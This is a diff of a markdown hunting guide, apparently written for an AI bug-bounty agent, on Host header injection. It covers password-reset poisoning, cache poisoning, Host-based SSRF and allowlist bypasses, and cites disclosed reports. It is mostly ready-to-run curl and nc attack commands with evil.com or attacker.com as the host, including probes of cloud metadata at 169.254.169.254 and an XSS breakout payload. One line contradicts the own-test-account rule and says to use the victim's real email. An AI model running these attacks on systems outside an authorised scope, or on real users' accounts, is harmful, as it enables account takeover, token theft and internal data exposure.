@@ -136,214 +136,235 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Crown Jewel Targets
 
-Host header injection that reaches password reset links = Critical (ATO for any user).
+Host header injection that reaches password reset links = Critical (ATO for any user). The class is a trust-primitive: the server builds absolute URLs, redirects, and routing decisions from an attacker-controlled header instead of its configured base.
 
 **Highest-value chains:**
-- **Password reset poisoning → ATO** — server uses Host header to construct reset link, attacker sets Host: evil.com → victim's reset link points to attacker → token captured → full ATO
-- **Cache poisoning via unkeyed Host** — CDN caches response with poisoned X-Forwarded-Host → mass XSS/redirect served to all users
-- **Routing-based SSRF** — `Host: 169.254.169.254` in internal forward proxy → cloud metadata access
-- **OAuth redirect_uri poisoning** — Host injection changes OAuth callback domain
+- **Password reset poisoning → ATO** — server uses Host to construct the reset link; attacker sets `Host: evil.com` → victim's reset link points at attacker → token captured → full ATO (DoD, Endless Group, Mavenlink, Concrete CMS)
+- **Cache poisoning via unkeyed Host / X-Forwarded-Host** — CDN caches a response poisoned with an attacker Host or X-Forwarded-Host → redirect/phishing served to all users, or a broken-port redirect DoS (HackerOne, Gratipay, Cloudflare cache-key)
+- **Routing-based SSRF / internal disclosure** — blank or internal `Host` reaches an internal vhost; `Host: 169.254.169.254` style targeting hits cloud metadata; blank Host on Apache leaks internal EC2 names (Ping Identity)
+- **Email spoofing** — mailer derives sender/link from Host or forwarding headers (oslo.io, Endless Group)
+- **OAuth redirect_uri poisoning** — Host injection changes the OAuth callback domain
+- **CRLF/smuggling in Host** — newlines in Host-derived config (Cloudflare Origin Rules `host_header` action) → request smuggling + cache poisoning (CVE-2025-12543 class)
+
+**Asset types that pay most:**
+- `/forgot-password`, `/Account/ForgotPassword`, any password-reset POST that generates an email
+- Any endpoint behind a CDN/cache (Cloudflare, Akamai, Fastly, Varnish, Nginx, HAProxy) that reflects Host into `Location` or HTML
+- Absolute URLs built from `HTTP_HOST`/`SERVER_NAME`/`request.Host` in HTML (canonical, og:url, script/link src, CSRF tokens)
+- Email-sending endpoints; staging/QA vhosts sharing an origin IP with prod; default vhosts
 
 ---
 
 ## Attack Surface Signals
 
 ```
-Any password reset / forgot-password endpoint
-Any app behind CDN/reverse proxy (Cloudflare, Varnish, Nginx, HAProxy)
-OAuth authorization endpoints
-Absolute URLs constructed from request host
-Email-sending endpoints
+Any 3xx response whose Location echoes the request Host
+Absence of a Host allowlist / ALLOWED_HOSTS config; default vhost answering any Host
+Responses embedding Host in HTML (canonical, og:url, link/script href) without encoding
+Proxies honoring X-Forwarded-Host / Forwarded: host= without a trusted-proxy allowlist
+Password reset / email endpoints returning 200 with no Host validation
+CDN presence (Via, X-Cache, CF-Cache-Status, Age) that multiplies a poisoned response
+Caches keyed on URL only (unkeyed headers) — check with Param Miner
 ```
 
 ---
 
 ## Step-by-Step Hunting Methodology
 
-### Phase 1 — Password Reset Poisoning
+### Phase 1 — Map Host-reflecting surface
+Intercept every 3xx and grep `Location`; crawl for absolute URLs in HTML; enumerate password-reset/email flows; find server-side link builders. Grep gf output for URLs with redirect/email/reset params.
+
+### Phase 2 — Baseline + direct Host override
 ```bash
-# Test Host header directly
+# Baseline first
+curl -s -I https://$TARGET/ | head -20
+
+# Direct Host override
 curl -s -X POST https://$TARGET/forgot-password \
   -H "Host: evil.com" \
   -H "Content-Type: application/json" \
   -d '{"email": "your-test-account@target.com"}'
 
-# X-Forwarded-Host (behind reverse proxy)
-curl -s -X POST https://$TARGET/forgot-password \
-  -H "Host: $TARGET" \
-  -H "X-Forwarded-Host: evil.com" \
-  -d "email=your-test-account@target.com"
-
-# X-Host header
-curl -s -X POST https://$TARGET/forgot-password \
-  -H "Host: $TARGET" \
-  -H "X-Host: evil.com" \
-  -d "email=your-test-account@target.com"
-
-# Port confusion
-curl -s -X POST https://$TARGET/forgot-password \
-  -H "Host: $TARGET:@evil.com" \
-  -d "email=your-test-account@target.com"
-
-# Check if reset email contains evil.com in reset link
-# Use your own test account — never use another user's email
+# Host with port
+curl -s -I https://$TARGET/ -H "Host: evil.com:443"
 ```
+Diff against baseline. If `Location`/HTML/email reflects `evil.com`, you have injection. Use your own test account only.
 
-### Phase 2 — Cache Poisoning via Host Header
+### Phase 3 — Pivot through Host-override headers
+When direct Host changes get 400/403/ignored, the app still trusts forwarding headers (Logitech/oslo.io pivot):
 ```bash
-# Test if X-Forwarded-Host is reflected in response
-curl -s https://$TARGET/ \
-  -H "Host: $TARGET" \
-  -H "X-Forwarded-Host: evil.com" | grep -i "evil.com"
-
-# Check if response is cacheable
-curl -sI https://$TARGET/ | grep -E "(Cache-Control|CF-Cache-Status|X-Cache|Age|Surrogate)"
-
-# If reflected + cacheable = cache poison candidate
-# Test with XSS payload (for PoC, use harmless signal first)
-curl -s "https://$TARGET/" \
-  -H "X-Forwarded-Host: collab-host.com"
-# Check collab for DNS/HTTP callback
-```
-
-### Phase 3 — SSRF via Host Header
-```bash
-# Internal forward proxies may honor Host for routing
-curl -s https://$TARGET/internal \
-  -H "Host: 169.254.169.254"
-
-# AWS metadata via Host-based SSRF
-curl -s "https://$TARGET/" \
-  -H "Host: 169.254.169.254" \
-  -H "X-Original-URL: /latest/meta-data/"
-
-# Port-based routing test
-curl -s https://$TARGET/ \
-  -H "Host: localhost:6379"  # Redis
-```
-
-### Phase 4 — OAuth / OIDC Poisoning
-```bash
-# Does OAuth flow use Host header for redirect_uri construction?
-curl -s "https://$TARGET/oauth/authorize?response_type=code&client_id=app" \
-  -H "Host: evil.com" | grep -i "redirect"
-```
-
-### Phase 5 — Header Fuzzing
-```bash
-# Headers to test
-HOST_HEADERS=(
-  "X-Forwarded-Host"
-  "X-Host"
-  "X-Forwarded-Server"
-  "X-HTTP-Host-Override"
-  "Forwarded"
-  "X-Original-URL"
-  "X-Rewrite-URL"
-  "X-Override-URL"
-  "X-Client-IP"
-  "X-Remote-IP"
-  "X-Remote-Addr"
-)
-
-for HEADER in "${HOST_HEADERS[@]}"; do
-  RESULT=$(curl -s -I "https://$TARGET/forgot-password" \
-    -H "$HEADER: evil.com" \
-    -X POST -d "email=test@test.com" | head -20)
-  echo "=== $HEADER ==="
-  echo "$RESULT"
+HOST_OVERRIDES=(X-Forwarded-Host Forwarded X-Host X-Original-Host X-Forwarded-Server \
+  X-HTTP-Host-Override X-Forwarded-Port X-Forwarded-For)
+for H in "${HOST_OVERRIDES[@]}"; do
+  echo "=== $H ==="
+  curl -s -X POST https://$TARGET/forgot-password \
+    -H "Host: $TARGET" -H "$H: evil.com" \
+    -d "email=test@test.com" | grep -io "evil.com" | head -1
 done
+# Forwarded RFC 7239 syntax
+curl -s -I https://$TARGET/ -H 'Forwarded: host=evil.com'
 ```
 
-### Phase 6 — Advanced Techniques
-
-**Duplicate Host header:**
-```
-GET /forgot-password HTTP/1.1
-Host: vulnerable.com
-Host: evil.com
-```
-Some servers (Nginx default, Tomcat) use the first; Apache uses the second. See which one the app honors.
-
-**Line wrapping (space before Header):**
-```
-GET /forgot-password HTTP/1.1
- Host: vulnerable.com
-Host: evil.com
-```
-The space-prefixed Host acts as a continuation marker, making the second `Host:` the effective value.
-
-**Absolute URL:**
-```
-GET https://vulnerable.com/forgot-password HTTP/1.1
-Host: evil.com
-```
-When an absolute URL is used in the request line, some proxies pass the Host header verbatim.
-
-**Host header pattern bypasses:**
-```
-Host: vulnerable.com.evil.com
-Host: evil.com/vulnerable.com
-Host: vulnerable.com?.evil.com
-Host: javascript:alert(1);            # XSS in debug/error modes
-```
-
-**Host header → SQLi:**
-In some DB-driven virtual hosting resolvers, the Host value is unsanitized and passed directly into SQL queries. Test:
-```
-Host: vulnerable.com' OR '1'='1
-```
-
-**AEM /api.json cache poison:**
-```
-GET /api.json HTTP/1.1
-Host: , X-Forwarded-Host: evil.com
-```
-
----
-
-## Chain Table
-
-| Finding | Chain to | Impact |
-|---------|----------|--------|
-| Password reset reflects Host | Use test account, confirm evil.com in link | High - ATO for any user |
-| Host reflected in response | Check if cacheable + add XSS payload | Cache poisoning |
-| Internal proxy honors Host | Probe 169.254.169.254 | SSRF → cloud metadata |
-| OAuth uses Host for redirect | Intercept auth code | ATO via OAuth code theft |
-
----
-
-## Validate with headed browser
-
-Before confirming exploitability, use the browser to validate in a real browser context. The AI Agent navigates a real Chromium instance to test client-side behavior that curl/Burp cannot simulate:
-
+### Phase 4 — Cache poisoning via Host
 ```bash
-# Simulate victim clicking password reset link from poisoned Host header
-openswarm-browser "Navigate to the password reset URL from the email (containing evil.com) and verify the browser sends the reset token to the attacker domain"
-
-# Verify redirect chain manipulation via browser navigation
-openswarm-browser "Go to https://target.com/forgot-password with Host: evil.com and follow the redirect chain in browser to confirm the Location header sends the user to evil.com"
-
-# Direct extraction (no API key needed)
-openswarm-browser extract <url> "<js_expression>"
+# Is X-Forwarded-Host reflected AND the response cacheable?
+curl -s https://$TARGET/ -H "Host: $TARGET" -H "X-Forwarded-Host: evil.com" | grep -i "evil.com"
+curl -sI https://$TARGET/ | grep -E "(Cache-Control|CF-Cache-Status|X-Cache|Age|Surrogate)"
+# Poison, then verify with a CLEAN second request (no evil headers) — cached body persists
+curl -s https://$TARGET/ | grep -i "evil.com"
+# Broken-port redirect DoS (HackerOne #409370 pattern)
+curl -s -I https://$TARGET/ -H "Host: www.$TARGET:123"
+# Absolute-URL cache poisoning ("Cracking the lens"): request-target as absolute URL
+curl -s https://$TARGET/ -H "Host: evil.com" --path-as-is --request-target 'https://www.hackerone.com/'
 ```
 
-Use direct `navigate`/`extract` commands when no AI agent is needed. Use the AI Agent (requires API key) for autonomous multi-step validation.
+### Phase 5 — SSRF / internal hostname via Host
+```bash
+curl -s https://$TARGET/internal -H "Host: 169.254.169.254"      # AWS metadata
+curl -s https://$TARGET/ -H "Host: 127.0.0.1"
+curl -s https://$TARGET/ -H "Host: "                             # blank Host → default vhost leak
+curl -s https://$TARGET/ -H "Host: localhost:6379"               # port-based routing
+```
 
-## Validation
+### Phase 6 — Advanced Host tampering
+```bash
+# Duplicate Host headers (Nginx/Tomcat take first, Apache takes last)
+printf 'GET / HTTP/1.1\r\nHost: target.com\r\nHost: evil.com\r\n\r\n' | nc $TARGET 443
 
-- ✅ Password reset: evil.com appears in reset URL in your own test account's email
-- ✅ Cache poison: fresh browser receives response with attacker-controlled content
-- ✅ SSRF: cloud metadata or internal service response returned
+# Space-prefixed continuation line
+printf 'GET / HTTP/1.1\r\n Host: target.com\r\nHost: evil.com\r\n\r\n' | nc $TARGET 443
 
-**Severity:**
-- Password reset → ATO for any user: High/Critical
-- Cache poisoning → mass XSS: High
-- SSRF → cloud metadata: High
-- Reflected only in uncacheable, non-email response: Low
-- CVSS 3.1: High (8.1 AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:N) — password reset → ATO
-- CVSS 3.1: High (8.1 AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:L/A:N) — cache poisoning → XSS
-- CVSS 3.1: High (7.5 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N) — SSRF via host header
+# Absolute-URL form
+curl -sk --request-target 'https://vulnerable.com/path' -H 'Host: evil.com' https://$TARGET/path
+
+# Allowlist bypass forms
+# Host: target.com.               (trailing dot)
+# Host: target.com.evil.com       (suffix)
+# Host: evil.com#target.com
+# Host: target.com@evil.com
+# Host: target.com:443@evil.com   (port/userinfo confusion)
+# Host: target.com:evil.com       (port contains domain)
+```
+
+### Phase 7 — Validate end-to-end
+Confirm the poisoned value reaches a victim channel: actual reset email delivered to the test account with `evil.com` link; cache serves poisoned body to a clean second request; redirect lands on attacker page. Then `validate_poc()` and log.
+
+---
+
+## Payload & Detection Patterns
+
+- **Direct Host override**: `Host: attacker.com`, `Host: attacker.com:443`
+- **Host-override headers** (when direct Host rejected):
+  - `X-Forwarded-Host: attacker.com`
+  - `Forwarded: host=attacker.com`
+  - `X-Forwarded-Host: target.com` + `X-Forwarded-Port: 123` (poison redirect → cache-poison DoS)
+  - `X-Forwarded-For: attacker.com` (some stacks read vhost from it)
+- **Content breakout**: `Host: attacker.com"><svg onload=alert(1)>`
+- **Blank/malformed Host** (default-vhost + internal-name disclosure): empty Host, `Host: 127.0.0.1`, internal hostname
+- **Absolute-URL cache poisoning**: `GET https://attacker.com/ HTTP/1.1` — cache keys on path, app reads Host
+- **Duplicate Host / line-folding / CR-LF in Host** → front/backend parse divergence → desync + smuggling (CVE-2025-12543)
+- **Interop**: `curl -H "Host: attacker.com" -sk <url>`; email triggers must use the victim's real email address
+
+---
+
+## Common Root Causes
+
+1. Server code builds absolute URLs from the incoming Host header instead of a configured canonical base URL.
+2. Reverse proxies/frameworks trust `X-Forwarded-Host`/`Forwarded`/`X-Forwarded-Port` from any client (no trusted-proxy allowlist).
+3. Default/fallback vhost answers any Host (no reject-unknown-Host 400, catch-all serves the app).
+4. No Host validation on password-reset / email generation flows.
+5. Caches keyed on URL/path only while app output depends on Host (unkeyed-header cache poisoning).
+6. Frameworks accepting malformed/duplicated Host (whitespace, CRLF) where proxy and backend disagree → smuggling + cache poisoning.
+7. Redirect/link-generation logic trusts `request.Host` for `Location` construction.
+8. Libraries/tools letting a user-supplied Host dictate cookie-scope/credential behavior (curl cookie engine).
+
+---
+
+## Bypass Techniques
+
+- **Allowlist suffix/pattern bypass**: trailing dot, `target.com.attacker.com`, `target.com@attacker.com`, `attacker.com#target.com`, `target.com:443@attacker.com`, IPv6 forms, port-trick.
+- **Header pivot**: when `Host` is filtered, use `X-Forwarded-Host` / `Forwarded: host=` / `X-Forwarded-Port` for the same sink (oslo.io case).
+- **Absolute-URL form** to exploit proxy-vs-backend host/port parse differences.
+- **Whitespace/tab/newline (CR/LF) inside the Host value** to smuggle/append headers or pass a strict validator while the backend reads a poisoned value (Undertow class).
+- **Duplicate `Host:` headers** (front takes first, backend takes last, or vice-versa) to smuggle an attacker host past the front.
+- **Port override** (`X-Forwarded-Port`) to poison redirects to a broken/attacker port for cache-poisoning DoS.
+
+---
+
+## Gate 0 Validation
+
+- Host injection on an unreachable/out-of-scope vanity vhost is Low — real impact requires a victim channel: another user's browser, the victim's inbox, or a shared cache.
+- Do NOT report plain Host reflection that only changes your own view. Demonstrate the poisoned value reaches another user.
+- Password reset: verify the email is genuinely delivered to the test account with the attacker link (self-test), and the program accepts email/self-XSS chains in scope.
+- Cache poisoning: show persistence (poisoned body served to a clean second request) and breadth (a page real users load), not one debug response.
+- Programs like Instacart reject Host-header reports outright unless victim-visible impact is proven. Phishing-to-self or attacker-already-controls-network-position reports are usually rejected — chain to observable impact or skip.
+
+---
+
+## Real Impact Examples
+
+- **Password reset poisoning → ATO**: reset link for the victim's email points to an attacker domain; token/email reaches the attacker (DoD #1108874, Endless #791293, Mavenlink #281575, Concrete CMS #226659).
+- **Web cache poisoning via unkeyed Host/X-Forwarded-Host**: all users served a redirect to an attacker site, defacement, or a broken-port redirect DoS on a CDN-backed site (HackerOne #409370, Gratipay #158482/#157465).
+- **Routing-based SSRF/internal access**: choosing an internal hostname in Host routes to an internal service — disclosure and sometimes access.
+- **Internal hostname disclosure**: blank Host on Apache returns default vhost page/error revealing internal EC2 names (Ping Identity #548094).
+- **Email spoofing**: Host reflected into sender/links of emails → attacker content appearing to come from the company (oslo.io #1072277).
+- **XSS/content spoofing**: Host written into HTML/links unencoded, or X-Forwarded-Host reflected into the page (Omise #1392935).
+- **Business-logic bypass**: Host influencing activation/OTP/payment flows.
+
+---
+
+## Disclosed Report Citations
+
+### Password reset poisoning → ATO
+
+- **H1 #1108874** — U.S. Dept of Defense: password reset link hijacking via Host Header Poisoning → account takeover; reset URL built from Host. Lesson: generate reset links from server config, never from the Host header.
+- **H1 #791293** — Endless Group: Host injected into the password-reset email, link pointed to a fake website. Lesson: email link generation must use a fixed base URL.
+- **H1 #1679969** — U.S. Dept of Defense: Host Header Injection on `Account/ForgotPassword` — changing Host to attacker.com in the reset POST produced a poisoned reset email. Lesson: whitelist Host on auth endpoints in any stack.
+
+### Cache poisoning / DoS
+
+- **H1 #409370** — HackerOne: DoS via cache poisoning — app trusted unkeyed `X-Forwarded-Host`/`X-Forwarded-Port`; attacker poisoned a redirect (`Host: www.hackerone.com:123`) that was cached and served to all users. Lesson: cache keying must include every header the app output depends on.
+- **H1 #1575912** — Cloudflare: HTTP request smuggling using newlines (CR/LF) in the `host_header` action parameter of Origin Rules. Lesson: even WAF providers must validate Host-derived config; CRLF in Host is a real smuggling primitive.
+
+### Override-header injection
+
+- **H1 #2627221** — RubyGems: Host Header Attack via `Forwarded: host=evil.com` — adding the header redirected to the attacker's site. Lesson: honor `Forwarded` only from trusted proxies.
+- **H1 #1392935** — Omise: XSS / content spoofing via `X-Forwarded-Host` reflected into the page. Lesson: forwarding headers are attacker input and must be encoded.
+- **H1 #1072277** — Logitech (oslo.io): Host injection; direct Host changes returned 403, so the researcher pivoted through other headers to reach the vulnerable path (email spoofing). Lesson: if Host is filtered, test every forwarding/override header for the same sink.
+
+### Open redirect / disclosure
+
+- **H1 #2828499** — Localize: open redirect by changing the Host header on the staging site. Lesson: even staging hosts need Host validation.
+- **H1 #158019** — Instacart: Host Header Injection/redirection on the main site. Lesson: program later refused similar Host-header reports — impact must be proven or it's rejected.
+- **H1 #548094** — Ping Identity: internal hostname disclosure from Apache via blank Host (default vhost returned internal EC2 name). Lesson: blank/default Host reveals internal names.
+- **H1 #13286** — IRCCloud: Host Header Injection — duplicate `Host:` line caused 301 `Location: <attacker-host>`. Lesson: duplicate Hosts and default-vhost acceptance let arbitrary Hosts reach the app.
+- **H1 #954402** — Dropcontact: Host Header Injection — changing Host changed the logout redirection (firstpromoter integration). Lesson: third-party redirect/integration endpoints that use Host are prime targets.
+
+### Library / infrastructure
+
+- **H1 #3516878** — curl: cross-origin cookie leak and injection risk when using a custom Host header — custom hostname used for cookie matching. Lesson: libraries must not let a user-supplied Host dictate cookie-scope behavior.
+
+Additional verified supporting reports: **#487** (HackerOne infra trusted `X-Forwarded-Host` → DNS cache poisoning), **#281575** (Mavenlink reset link from modified Host), **#226659** (Concrete CMS reset poisoning), **#158482/#157465** (Gratipay Host poisoning → 301 cache poisoning), **#1098948** (Kartpay Host → open redirect; activation/OTP/payment bypass potential), **#2076786** (inDrive QA host header injection), **#3027461** (Cloudflare cache-key/WAF bypass via header overflow). CVEs: **CVE-2025-12543** (Undertow accepts malformed Host → desync/cache-poisoning/SSRF), **CVE-2025-23001** (CTFd fails to validate Host → phishing, reset poisoning, cache poisoning).
+
+---
+
+## Validation Subagent
+
+- Re-run each PoC (curl with poisoned Host / forwarding headers) and confirm: (1) the reflected Host appears in `Location`, HTML, or the generated email link; (2) for cache poisoning, a clean second request still returns the poisoned body; (3) for reset poisoning, the email link actually targets the attacker domain.
+- Check assumptions: is the cache actually shared by real users? Is the email actually sent with the poisoned link (not just returned in the HTTP response)? Is the vhost in scope?
+- Verify bypasses genuinely pass a strict Host allowlist (trailing dot, @-trick, port tricks, override headers) rather than relying on an already-vulnerable parser.
+- Separate request-smuggling/parse-difference from cache-poisoning root causes in the report.
+- Ensure the report includes a victim-visible impact step (second user's browser, recipient's inbox, or a cache serving others), not only the researcher's own response.
+
+---
+
+## Related Skills & Chains
+
+- **`hunt-cache-poison`** — Unkeyed Host/X-Forwarded-Host cache poisoning is the same edge-cache primitive: reflect + cache → redirect/phishing/DoS. Chain: Host poison → cached attacker redirect → victim ATO via OAuth/phishing.
+- **`hunt-ssrf`** — Routing-based SSRF via Host: choosing an internal hostname in Host reaches internal services / cloud metadata. Chain: blank-Host vhost leak → internal route discovery → SSRF.
+- **`hunt-ato`** — Password reset poisoning is a direct ATO chain: Host poison → poisoned reset link → token theft → account takeover. Feeds the hunt-ato taxonomy as one of the reset-token lifecycle paths.
+- **`hunt-open-redirect`** — Host reflected into `Location`/redirect logic is an open-redirect primitive. Chain: Host-based redirect → OAuth code theft.
+- **`hunt-http-smuggling`** — CRLF in Host-derived config (CVE-2025-12543 class, Cloudflare Origin Rules) is a desync primitive → smuggling + cache poisoning.
+- **`triage-validation`** — Apply the Victim-Channel Gate: Host reflection with no victim-visible channel (inbox/cache/other user) is rejected. Require the email screenshot or clean-second-request cache proof, not just curl `Location`.
 
 ---
 
